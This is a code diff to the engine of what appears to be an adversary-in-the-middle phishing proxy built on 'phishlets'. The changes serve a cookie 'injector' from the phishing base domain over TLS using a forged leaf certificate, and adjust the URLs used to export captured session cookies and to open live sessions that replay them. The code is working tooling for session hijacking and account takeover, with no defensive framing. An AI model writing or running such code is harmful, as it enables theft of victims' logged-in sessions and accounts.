@@ -118,7 +118,16 @@ class Engine extends EventEmitter {
     });
     this.proxy.addPhishlet = this.proxy.addPhishlet.bind(this.proxy);
 
-    this.live = new LiveSessionStore({ port: 0, host: '127.0.0.1' });
+    this.live = new LiveSessionStore({
+      port: 0,
+      // Serve the injector from the base domain over TLS so the planted cookies
+      // land on a host that actually owns them (see LiveSessionStore).
+      host: this.baseDomain,
+      tls: this.proxy.ca ? (() => {
+        const leaf = this.proxy.ca.leafFor(this.baseDomain);
+        return leaf ? { key: leaf.keyPem, cert: leaf.certPem } : null;
+      })() : null
+    });
     await this.live.start();
 
     this.acme = new AcmeManager({
@@ -356,7 +365,7 @@ class Engine extends EventEmitter {
     } : null;
 
     const primary = this.primaryHost(session.phishlet);
-    const targetUrl = `https://${primary}/`;
+    const targetUrl = `https://${primary}${this.httpsPort === 443 ? '' : `:${this.httpsPort}`}/`;
 
     if (format === 'cookies.txt') {
       return { format, filename: `session-${id.slice(0, 8)}-cookies.txt`, content: buildCookiesTxt(cookies, id) };
@@ -387,7 +396,7 @@ class Engine extends EventEmitter {
     const latest = this.db.latestCookies(id);
     if (!latest) throw new Error('session has no cookie snapshot yet');
     const primary = this.primaryHost(session.phishlet);
-    const targetUrl = `https://${primary}/`;
+    const targetUrl = `https://${primary}${this.httpsPort === 443 ? '' : `:${this.httpsPort}`}/`;
     const token = this.live.register({ cookies: latest.cookies, targetUrl, phishHost: primary });
     const url = this.live.url(token);
     this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
